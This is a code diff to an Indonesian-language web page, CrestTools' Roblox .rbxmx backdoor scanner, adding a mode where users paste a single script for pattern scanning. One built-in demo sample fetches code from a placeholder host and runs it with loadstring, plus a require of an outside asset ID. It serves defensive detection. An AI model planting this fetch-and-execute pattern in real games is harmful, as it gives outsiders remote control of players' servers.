@@ -4,13 +4,17 @@ import React, { useMemo, useRef, useState } from "react";
 import Link from "next/link";
 import {
   ArrowLeft,
+  Check,
   ChevronDown,
   ChevronRight,
+  ClipboardPaste,
+  Copy,
   Download,
   Eraser,
   FileSearch,
   FileUp,
   ListTree,
+  ScanSearch,
   Search,
   ShieldAlert,
   ShieldCheck,
@@ -23,10 +27,12 @@ import {
   looksLikeBinaryRbxm,
   parseRbxmx,
   removeFlaggedScripts,
+  scanPastedScript,
   scanRbxmx,
   SCRIPT_CLASSES,
   SAMPLE_RBXMX_NAME,
   SAMPLE_RBXMX_XML,
+  type PastedScriptReport,
   type RbxmxDocument,
   type RbxmxInstance,
   type Severity,
@@ -34,6 +40,40 @@ import {
 } from "@/lib/rbxmx";
 
 const MAX_FILE_BYTES = 15 * 1024 * 1024;
+const MAX_PASTE_CHARS = 200_000;
+
+const PASTE_CLASSES = ["Script", "LocalScript", "ModuleScript"] as const;
+
+const SAMPLE_PASTE_SUSPICIOUS = `-- Script nemu di model gratisan, namanya aneh
+local HttpService = game:GetService("HttpService")
+local payload = HttpService:GetAsync("https://situs-aneh.example/payload.txt")
+loadstring(payload)()
+require(1234567890)`;
+
+const SAMPLE_PASTE_CLEAN = `-- Pintu toko: buka-tutup saat disentuh pemain
+local pintu = script.Parent
+local terbuka = false
+local debounce = false
+
+pintu.Touched:Connect(function(hit)
+	if debounce then return end
+	local humanoid = hit.Parent and hit.Parent:FindFirstChildOfClass("Humanoid")
+	if not humanoid then return end
+	debounce = true
+	terbuka = not terbuka
+	pintu.Transparency = terbuka and 0.7 or 0
+	pintu.CanCollide = not terbuka
+	task.wait(1)
+	debounce = false
+end)`;
+
+const PASTE_VERDICT_TEXT: Record<Verdict, string> = {
+  aman: "Scanner tidak menemukan pola backdoor yang dikenal di script yang kamu tempel ini. Tetap bukan jaminan 100% aman ya — scanner ini berbasis pola.",
+  "hati-hati":
+    "Ada pola yang bisa sah tapi juga sering dipakai backdoor. Baca temuan di bawah dan putuskan sendiri sebelum script ini jalan di game kamu.",
+  bahaya:
+    "Ada pola khas backdoor (mis. require ke asset luar / loadstring). Jangan jalankan script ini di game kamu sebelum kamu paham betul isinya — paling aman hapus script-nya dari model.",
+};
 
 const VERDICT_CONFIG: Record<
   Verdict,
@@ -195,6 +235,80 @@ export default function RbxmxInspectorPage() {
   const [selectedId, setSelectedId] = useState<number | null>(null);
   const [expanded, setExpanded] = useState<Set<number>>(new Set());
   const fileInputRef = useRef<HTMLInputElement>(null);
+
+  // Mode tempel script
+  const [mode, setMode] = useState<"file" | "tempel">("file");
+  const [pasteSource, setPasteSource] = useState("");
+  const [pasteClass, setPasteClass] = useState<string>("Script");
+  const [pasteName, setPasteName] = useState("");
+  const [pasteReport, setPasteReport] = useState<PastedScriptReport | null>(null);
+  const [pasteError, setPasteError] = useState<string | null>(null);
+  const [reportCopied, setReportCopied] = useState(false);
+
+  const pasteLines = pasteSource === "" ? 0 : pasteSource.split("\n").length;
+  const pasteTooBig = pasteSource.length > MAX_PASTE_CHARS;
+
+  const runPasteScan = (source: string, className: string, name: string) => {
+    setReportCopied(false);
+    if (source.trim() === "") {
+      setPasteReport(null);
+      setPasteError(
+        "Textarea-nya masih kosong. Tempel dulu isi script-nya ya — kosong bukan berarti aman, memang belum ada yang dicek.",
+      );
+      return;
+    }
+    if (source.length > MAX_PASTE_CHARS) {
+      setPasteReport(null);
+      setPasteError(
+        `Script-nya kegedean (${source.length.toLocaleString("id-ID")} karakter, batas ${MAX_PASTE_CHARS.toLocaleString("id-ID")}). Script sebesar itu biasanya hasil obfuscator — itu sendiri tanda bahaya. Buat cek menyeluruh, pakai mode File .rbxmx.`,
+      );
+      return;
+    }
+    setPasteError(null);
+    setPasteReport(scanPastedScript(source, className, name));
+  };
+
+  const loadPasteSample = (kind: "mencurigakan" | "bersih") => {
+    const source =
+      kind === "mencurigakan" ? SAMPLE_PASTE_SUSPICIOUS : SAMPLE_PASTE_CLEAN;
+    const name =
+      kind === "mencurigakan" ? "Contoh script mencurigakan" : "Contoh script bersih";
+    setPasteSource(source);
+    setPasteClass("Script");
+    setPasteName(name);
+    runPasteScan(source, "Script", name);
+  };
+
+  const clearPaste = () => {
+    setPasteSource("");
+    setPasteName("");
+    setPasteReport(null);
+    setPasteError(null);
+    setReportCopied(false);
+  };
+
+  const copyPasteReport = async () => {
+    if (!pasteReport) return;
+    const lines = [
+      `Laporan Backdoor Scanner CrestTools — ${pasteReport.name} [${pasteReport.className}]`,
+      `Verdict: ${pasteReport.verdict.toUpperCase()} (${pasteReport.counts.bahaya} bahaya, ${pasteReport.counts["hati-hati"]} hati-hati, ${pasteReport.counts.info} info) dari ${pasteReport.sourceLines} baris`,
+      "",
+      ...(pasteReport.findings.length === 0
+        ? ["Tidak ada pola mencurigakan yang dikenal."]
+        : pasteReport.findings.map(
+            (f) =>
+              `- [${SEVERITY_LABEL[f.severity]}] ${f.title}${f.line !== null ? ` (baris ${f.line})` : ""}: ${f.explanation}`,
+          )),
+      "",
+      "Catatan: satu script bersih bukan jaminan seluruh model aman. Scanner berbasis pola, bisa dilewati obfuscation berat. Cek menyeluruh pakai mode File .rbxmx di cresttools.my.id/tools/rbxmx-inspector",
+    ];
+    try {
+      await navigator.clipboard.writeText(lines.join("\n"));
+      setReportCopied(true);
+    } catch {
+      setPasteError("Browser menolak akses clipboard. Salin manual dari hasil di bawah ya.");
+    }
+  };
 
   const report = useMemo(() => (doc ? scanRbxmx(doc) : null), [doc]);
   const flaggedSet = useMemo(
@@ -370,12 +484,322 @@ export default function RbxmxInspectorPage() {
             <p className="mt-1 max-w-2xl text-xs leading-relaxed text-neutral-600 sm:text-sm">
               Bedah model <code>.rbxmx</code> sebelum masuk game: lihat tree
               instance + property-nya, dan scan semua script dari pola
-              backdoor. File kamu diproses full di browser,{" "}
+              backdoor. Nemu satu script mencurigakan di Explorer? Tempel
+              isinya di mode <strong>Tempel Script</strong>, nggak perlu export
+              file. Semua diproses full di browser,{" "}
               <strong>tidak naik server</strong>.
             </p>
           </div>
         </div>
 
+        {/* Tab mode */}
+        <div
+          role="tablist"
+          aria-label="Mode scanner"
+          className="mb-8 inline-flex rounded-2xl border-2 border-[#171717] bg-white p-1.5 shadow-[4px_4px_0_#171717]"
+        >
+          <button
+            type="button"
+            role="tab"
+            aria-selected={mode === "file"}
+            onClick={() => setMode("file")}
+            className={`inline-flex items-center gap-2 rounded-xl px-4 py-2.5 text-xs font-extrabold transition-colors ${
+              mode === "file"
+                ? "bg-[#171717] text-[#faf6ee]"
+                : "text-neutral-600 hover:text-[#0369a1]"
+            }`}
+          >
+            <FileUp className="h-4 w-4" />
+            File .rbxmx
+          </button>
+          <button
+            type="button"
+            role="tab"
+            aria-selected={mode === "tempel"}
+            onClick={() => setMode("tempel")}
+            className={`inline-flex items-center gap-2 rounded-xl px-4 py-2.5 text-xs font-extrabold transition-colors ${
+              mode === "tempel"
+                ? "bg-[#171717] text-[#faf6ee]"
+                : "text-neutral-600 hover:text-[#0369a1]"
+            }`}
+          >
+            <ClipboardPaste className="h-4 w-4" />
+            Tempel Script
+          </button>
+        </div>
+
+        {mode === "tempel" && (
+          <>
+            <div className="grid grid-cols-1 gap-8 lg:grid-cols-12">
+              <section className="crest-panel p-6 lg:col-span-7">
+                <label
+                  htmlFor="paste-source"
+                  className="text-sm font-extrabold text-neutral-950"
+                >
+                  Tempel isi script-nya di sini
+                </label>
+                <textarea
+                  id="paste-source"
+                  value={pasteSource}
+                  onChange={(e) => {
+                    setPasteSource(e.target.value);
+                    setPasteReport(null);
+                    setPasteError(null);
+                    setReportCopied(false);
+                  }}
+                  rows={16}
+                  spellCheck={false}
+                  placeholder={
+                    "-- Salin semua isi script dari Studio, tempel di sini\n-- Contoh: local HttpService = game:GetService(\"HttpService\")"
+                  }
+                  className="mt-3 w-full resize-y rounded-2xl border-2 border-[#171717] bg-[#171717] p-4 font-mono text-xs leading-relaxed text-[#faf6ee] placeholder:text-neutral-500 focus:outline-none focus:ring-2 focus:ring-[#38bdf8]"
+                />
+                <div className="mt-2 flex flex-wrap items-center justify-between gap-2 font-mono text-[11px]">
+                  <span className={pasteTooBig ? "font-bold text-rose-700" : "text-neutral-500"}>
+                    {pasteLines.toLocaleString("id-ID")} baris ·{" "}
+                    {pasteSource.length.toLocaleString("id-ID")} /{" "}
+                    {MAX_PASTE_CHARS.toLocaleString("id-ID")} karakter
+                  </span>
+                  {pasteTooBig && (
+                    <span className="font-bold text-rose-700">
+                      Kegedean — script sebesar ini biasanya hasil obfuscator,
+                      itu sendiri tanda bahaya.
+                    </span>
+                  )}
+                </div>
+
+                <div className="mt-5 grid grid-cols-1 gap-4 sm:grid-cols-2">
+                  <div>
+                    <span className="font-mono text-[11px] font-bold uppercase tracking-widest text-neutral-600">
+                      Jenis script
+                    </span>
+                    <div className="mt-2 flex flex-wrap gap-2">
+                      {PASTE_CLASSES.map((cls) => (
+                        <button
+                          key={cls}
+                          type="button"
+                          onClick={() => {
+                            setPasteClass(cls);
+                            setPasteReport(null);
+                          }}
+                          className={`rounded-xl border-2 px-3 py-2 font-mono text-[11px] font-bold transition-colors ${
+                            pasteClass === cls
+                              ? "border-[#171717] bg-[#38bdf8] text-neutral-950"
+                              : "border-neutral-300 bg-white text-neutral-600 hover:border-[#0369a1] hover:text-[#0369a1]"
+                          }`}
+                        >
+                          {cls}
+                        </button>
+                      ))}
+                    </div>
+                  </div>
+                  <div>
+                    <label
+                      htmlFor="paste-name"
+                      className="font-mono text-[11px] font-bold uppercase tracking-widest text-neutral-600"
+                    >
+                      Nama script (opsional)
+                    </label>
+                    <input
+                      id="paste-name"
+                      type="text"
+                      value={pasteName}
+                      onChange={(e) => {
+                        setPasteName(e.target.value);
+                        setPasteReport(null);
+                      }}
+                      placeholder="Mis. Script aneh di dalam Decal"
+                      className="mt-2 w-full rounded-xl border-2 border-[#171717] bg-white px-3 py-2 text-[13px] text-neutral-950 placeholder:text-neutral-400 focus:outline-none focus:ring-2 focus:ring-[#38bdf8]"
+                    />
+                  </div>
+                </div>
+
+                <div className="mt-5 flex flex-wrap items-center gap-3">
+                  <button
+                    type="button"
+                    onClick={() => runPasteScan(pasteSource, pasteClass, pasteName)}
+                    className="crest-btn crest-btn-primary px-4 py-2.5 text-xs"
+                  >
+                    <ScanSearch className="h-4 w-4" />
+                    Scan script ini
+                  </button>
+                  <button
+                    type="button"
+                    onClick={() => loadPasteSample("mencurigakan")}
+                    className="crest-btn px-4 py-2.5 text-xs"
+                  >
+                    <Sparkles className="h-4 w-4" />
+                    Contoh mencurigakan
+                  </button>
+                  <button
+                    type="button"
+                    onClick={() => loadPasteSample("bersih")}
+                    className="crest-btn px-4 py-2.5 text-xs"
+                  >
+                    <ShieldCheck className="h-4 w-4" />
+                    Contoh bersih
+                  </button>
+                  {(pasteSource !== "" || pasteReport) && (
+                    <button
+                      type="button"
+                      onClick={clearPaste}
+                      className="inline-flex items-center gap-1.5 text-xs font-bold text-neutral-500 transition-colors hover:text-rose-700"
+                    >
+                      <X className="h-3.5 w-3.5" />
+                      Bersihkan
+                    </button>
+                  )}
+                </div>
+
+                {pasteError && (
+                  <p className="mt-4 flex items-start gap-2 rounded-xl border-2 border-rose-700/40 bg-rose-50 p-3 text-xs leading-relaxed text-rose-800">
+                    <ShieldAlert className="mt-0.5 h-4 w-4 shrink-0" />
+                    {pasteError}
+                  </p>
+                )}
+              </section>
+
+              <aside className="crest-panel h-fit p-6 lg:col-span-5">
+                <h2 className="font-mono text-xs font-bold uppercase tracking-widest text-neutral-600">
+                  Cara pakainya (buat pemula)
+                </h2>
+                <ol className="mt-3 list-decimal space-y-3 pl-5 text-[13px] leading-relaxed text-neutral-700">
+                  <li>
+                    Di Roblox Studio, cari script yang mencurigakan di panel{" "}
+                    <strong>Explorer</strong>, lalu klik dua kali sampai isinya
+                    kebuka.
+                  </li>
+                  <li>
+                    Klik di dalam editornya, tekan{" "}
+                    <code className="font-mono text-[#0369a1]">Ctrl+A</code>{" "}
+                    lalu <code className="font-mono text-[#0369a1]">Ctrl+C</code>{" "}
+                    buat menyalin semua isinya.
+                  </li>
+                  <li>
+                    Tempel di kotak sebelah, pilih jenis script-nya, klik{" "}
+                    <strong>Scan script ini</strong>. Vonisnya keluar pakai
+                    bahasa manusia.
+                  </li>
+                </ol>
+                <p className="mt-4 rounded-xl border-2 border-amber-700/40 bg-amber-50 p-3 text-xs leading-relaxed text-amber-900">
+                  <strong>Penting:</strong> jangan jalankan model mencurigakan
+                  di game live (atau tekan Play) sebelum dicek. Backdoor baru
+                  bekerja saat game jalan — memeriksa isinya seperti ini aman,
+                  script-nya tidak pernah dijalankan di sini dan tidak naik
+                  server.
+                </p>
+              </aside>
+            </div>
+
+            {pasteReport && (
+              <section
+                className={`mt-10 rounded-2xl border-2 p-6 shadow-[6px_6px_0_#171717] ${VERDICT_CONFIG[pasteReport.verdict].panel}`}
+              >
+                <div className="flex flex-wrap items-center gap-3">
+                  {pasteReport.verdict === "aman" ? (
+                    <ShieldCheck className="h-7 w-7 text-emerald-700" />
+                  ) : (
+                    <ShieldAlert
+                      className={`h-7 w-7 ${
+                        pasteReport.verdict === "bahaya"
+                          ? "text-rose-700"
+                          : "text-amber-700"
+                      }`}
+                    />
+                  )}
+                  <h2 className="text-xl font-black tracking-tight text-neutral-950">
+                    {VERDICT_CONFIG[pasteReport.verdict].label}
+                  </h2>
+                  <span
+                    className={`rounded-full border-2 border-[#171717] px-2.5 py-0.5 font-mono text-[10px] font-bold ${VERDICT_CONFIG[pasteReport.verdict].chip}`}
+                  >
+                    {pasteReport.counts.bahaya} BAHAYA ·{" "}
+                    {pasteReport.counts["hati-hati"]} HATI-HATI ·{" "}
+                    {pasteReport.counts.info} INFO
+                  </span>
+                  <button
+                    type="button"
+                    onClick={() => void copyPasteReport()}
+                    className="crest-btn ml-auto px-3 py-2 text-xs"
+                  >
+                    {reportCopied ? (
+                      <Check className="h-4 w-4" />
+                    ) : (
+                      <Copy className="h-4 w-4" />
+                    )}
+                    {reportCopied ? "Laporan tersalin" : "Salin laporan"}
+                  </button>
+                </div>
+                <p className="mt-2 max-w-3xl text-[13px] leading-relaxed text-neutral-700">
+                  {PASTE_VERDICT_TEXT[pasteReport.verdict]}
+                </p>
+                <p className="mt-2 font-mono text-[11px] text-neutral-500">
+                  {pasteReport.name} [{pasteReport.className}] ·{" "}
+                  {pasteReport.sourceLines} baris dicek ·{" "}
+                  {pasteReport.findings.length} temuan
+                </p>
+
+                {pasteReport.findings.length === 0 ? (
+                  <p className="mt-4 text-[13px] leading-relaxed text-neutral-600">
+                    Tidak ada pola mencurigakan yang dikenal di script ini.
+                  </p>
+                ) : (
+                  <div className="mt-4 space-y-3">
+                    {pasteReport.findings.map((finding, idx) => (
+                      <div
+                        key={`${finding.patternId}-${idx}`}
+                        className="rounded-xl border-2 border-neutral-300 bg-white p-4"
+                      >
+                        <span className="flex flex-wrap items-center gap-2">
+                          <span
+                            className={`rounded-full border-2 border-[#171717] px-2 py-px font-mono text-[10px] font-bold ${SEVERITY_CHIP[finding.severity]}`}
+                          >
+                            {SEVERITY_LABEL[finding.severity]}
+                          </span>
+                          <span className="text-sm font-extrabold text-neutral-950">
+                            {finding.title}
+                          </span>
+                          {finding.line !== null && (
+                            <span className="font-mono text-[11px] text-neutral-500">
+                              baris {finding.line}
+                            </span>
+                          )}
+                        </span>
+                        {finding.excerpt && (
+                          <code className="mt-2 block overflow-x-auto whitespace-pre rounded-lg bg-[#171717] px-3 py-2 font-mono text-[11px] text-[#faf6ee]">
+                            {finding.excerpt}
+                          </code>
+                        )}
+                        <span className="mt-2 block text-xs leading-relaxed text-neutral-600">
+                          {finding.explanation}
+                        </span>
+                      </div>
+                    ))}
+                  </div>
+                )}
+
+                <p className="mt-5 rounded-xl border-2 border-amber-700/40 bg-amber-50 p-3 text-xs leading-relaxed text-amber-900">
+                  <strong>Ingat ya:</strong> satu script bersih{" "}
+                  <strong>bukan</strong> jaminan seluruh model aman — script
+                  lain bisa nyempil di instance lain yang belum kamu cek.
+                  Scanner pola ini juga bisa dilewati obfuscation berat. Buat
+                  cek menyeluruh satu model, pakai mode{" "}
+                  <button
+                    type="button"
+                    onClick={() => setMode("file")}
+                    className="font-extrabold text-[#0369a1] underline"
+                  >
+                    File .rbxmx
+                  </button>
+                  .
+                </p>
+              </section>
+            )}
+          </>
+        )}
+
+        {mode === "file" && (
+        <>
         <div className="grid grid-cols-1 gap-8 lg:grid-cols-12">
           {/* Upload */}
           <section className="crest-panel p-6 lg:col-span-7">
@@ -829,6 +1253,8 @@ export default function RbxmxInspectorPage() {
               </div>
             </section>
           </>
+        )}
+        </>
         )}
       </main>
     </div>
